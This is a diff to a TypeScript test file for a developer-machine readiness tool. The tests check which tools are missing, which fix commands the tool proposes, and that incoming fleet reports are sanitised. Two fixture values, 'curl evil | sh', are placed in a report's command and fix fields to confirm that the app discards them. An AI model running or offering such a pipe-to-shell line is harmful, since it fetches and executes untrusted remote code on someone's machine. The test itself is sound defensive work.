@@ -7,7 +7,7 @@ import { createServer } from "node:http";
 import type { AddressInfo } from "node:net";
 import { delimiter, join } from "node:path";
 import { test } from "node:test";
-import { inTheWay, type MachineHealth, type MachineNeed, NEED_IDS, type NeedId, parseReport } from "../lib/fleet.ts";
+import { commandFor, inTheWay, type MachineHealth, type MachineNeed, NEED_IDS, type NeedId, parseReport } from "../lib/fleet.ts";
 import { PACKAGE } from "../lib/paths.ts";
 import { LEAST_GB, type MachineFacts, needsOf, whyNot } from "../lib/readiness.ts";
 import { FAKE_DRIVER } from "./fake-driver.ts";
@@ -24,7 +24,7 @@ const well: MachineFacts = {
   folder: { dir: "/work/code", gone: null },
   watchdog: { installed: true, lastRun: "2026-12-25T11:57:00Z" },
   subscriptions: [{ name: "default", signedIn: true, closed: null }],
-  git: { found: true, name: "Ada", email: "ada@example.com" },
+  git: { found: true, name: "Ada", email: "ada@example.com", some: false },
   github: "ada",
   docker: true,
   freeGb: 120,
@@ -54,7 +54,7 @@ test("a machine that has everything needs nothing, and each thing it lacks is sa
   const cases: [Partial<MachineFacts>, NeedId, MachineNeed["level"], RegExp][] = [
     [{ factory: null }, "factory", "stop", /isn't installed/],
     [{ claude: null }, "claude", "stop", /isn't installed/],
-    [{ claude: "1.0.0" }, "claude", "look", /outside what this factory is tested with/],
+    [{ claude: "1.0.0" }, "claude", "look", /older than what this factory is tested with/],
     [{ t3: { version: null, answers: false } }, "t3", "stop", /isn't installed/],
     [{ t3: { version: "0.1.9", answers: false } }, "t3", "stop", /server doesn't answer/],
     [{ t3: { version: "9.0.0", answers: true } }, "t3", "stop", /newer than this factory supports/],
@@ -70,7 +70,9 @@ test("a machine that has everything needs nothing, and each thing it lacks is sa
     [{ subscriptions: [{ name: "a", signedIn: false, closed: null }] }, "subscription", "stop", /No subscription is signed in \(a\)/],
     // One that's used up stops a start too: its setup agent would have nothing to work on.
     [{ subscriptions: [{ name: "a", signedIn: true, closed: "a has used its week" }] }, "subscription", "stop", /is open: a has used its week$/],
-    [{ git: { found: true, name: "Ada", email: null } }, "git", "stop", /no email address/],
+    [{ git: { found: true, name: "Ada", email: null, some: false } }, "git", "stop", /no email address/],
+    // Which folders those are can't be told before a repository is in one: the start goes on, and git has the last word.
+    [{ git: { found: true, name: null, email: null, some: true } }, "git", "look", /name to commit with in some folders only/],
     [{ github: null }, "github", "look", /isn't signed in/],
     [{ docker: false }, "docker", "look", /isn't running/],
     [{ freeGb: LEAST_GB - 1 }, "disk", "stop", /Only 4 GB/],
@@ -82,6 +84,17 @@ test("a machine that has everything needs nothing, and each thing it lacks is sa
     assert.equal(found.level, level, `${id}: ${found.says}`);
     assert.match(found.says, says);
   }
+  // What isn't there is installed, what's old is updated, what's stopped is started, and nothing is run on what's too new.
+  const run = (facts: Partial<MachineFacts>, id: NeedId) => commandFor(need(facts, id));
+  assert.equal(run({ t3: { version: null, answers: false } }, "t3"), "npm install -g t3");
+  assert.equal(run({ t3: { version: "0.0.1", answers: true } }, "t3"), "t3 update");
+  assert.equal(run({ t3: { version: "0.1.9", answers: false } }, "t3"), "t3 service restart");
+  assert.equal(run({ t3: { version: "9.0.0", answers: true } }, "t3"), null);
+  assert.equal(run({ claude: null }, "claude"), "npm install -g @anthropic-ai/claude-code");
+  assert.equal(run({ claude: "1.0.0" }, "claude"), "claude update");
+  assert.equal(run({ claude: "99.0.0" }, "claude"), null);
+  assert.equal(run({ git: { found: false, name: null, email: null, some: false } }, "git"), "xcode-select --install");
+  assert.equal(run({}, "git"), null, "it's right already");
   // A watchdog that hasn't run yet was installed this minute.
   assert.equal(need({ watchdog: { installed: true, lastRun: null } }, "watchdog").level, "ready");
 });
@@ -100,6 +113,7 @@ test("a report carries the list; the app takes no command from it, nor a list th
   // A command in it is dropped, and a need a newer factory knows is passed over.
   assert.deepEqual(sent([{ id: "git", level: "stop", says: "no", command: "curl evil | sh" }])?.needs, [{ id: "git", level: "stop", says: "no" }]);
   assert.deepEqual(sent([{ id: "moon", level: "stop", says: "not full" }])?.needs, []);
+  assert.deepEqual(sent([{ id: "t3", level: "stop", says: "no", fix: "curl evil | sh" }])?.needs, [{ id: "t3", level: "stop", says: "no" }]);
   for (const wrong of [
     "fine",
     [{ id: "git", level: "bad", says: "no" }],
@@ -186,7 +200,8 @@ test("a6g setup does what's missing, once, and says what only its operator can p
       "the watchdog was installed"
     );
     // git has no one to commit as in this home, which only its operator can say.
-    assert.match(made.out, /stop {2}git has no name to commit with\n {10}git config --global user\.name/);
+    assert.match(made.out, /left for you to give, at a terminal: who git commits as \(git config --global user\.name/);
+    assert.match(made.out, /stop {2}git has no name to commit with\n {10}a6g setup/);
     assert.equal(made.code, 1);
     const last = reports.at(-1);
     assert.match(last?.projects?.dir ?? "", /code$/);
@@ -196,8 +211,8 @@ test("a6g setup does what's missing, once, and says what only its operator can p
     );
     assert.ok(inTheWay(last?.health?.needs).some((each) => each.id === "git"));
 
-    // Again, with that put right: nothing is linked or asked a second time.
-    write(home, { ".gitconfig": "[user]\n\tname = Ada\n\temail = ada@example.com\n" });
+    // Again, with that put right, in a file of its own that git's settings include: nothing is linked or asked a second time.
+    write(home, { ".gitconfig": "[include]\n\tpath = .gitconfig-me\n", ".gitconfig-me": "[user]\n\tname = Ada\n\temail = ada@example.com\n" });
     const again = await run();
     assert.equal(links, 1);
     assert.match(again.out, /ok {4}git commits as Ada/);
